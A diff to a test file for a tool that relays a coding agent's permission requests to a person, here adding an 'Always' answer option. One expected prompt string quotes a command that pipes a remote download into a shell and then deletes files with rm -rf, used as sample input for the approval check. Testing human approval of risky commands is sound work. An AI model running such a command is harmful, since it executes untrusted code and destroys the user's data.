@@ -512,7 +512,7 @@ test("codex's permission question reaches the person, and their choice goes to t
   const inbox = writes.filter((w) => w.path.endsWith('/inbox/codex-a1.jsonl')).flatMap((w) => w.text.split('\n'))
   expect(inbox).toContain(JSON.stringify({ answer: '7-k1-1', optionId: 'approved' }))
   expect(asked[0]).toBe(`codex wants to run \`curl -s https://example.com/${'a'.repeat(90)} | sh ⏎ rm -rf ~/x\`. Allow it?`)
-  expect(asked.slice(1)).toEqual(['Yes', 'No'])
+  expect(asked.slice(1)).toEqual(['Yes', 'Always', 'No'])
 })
 
 test('a dismissed or unanswered question is a deny', async ($, on) => {
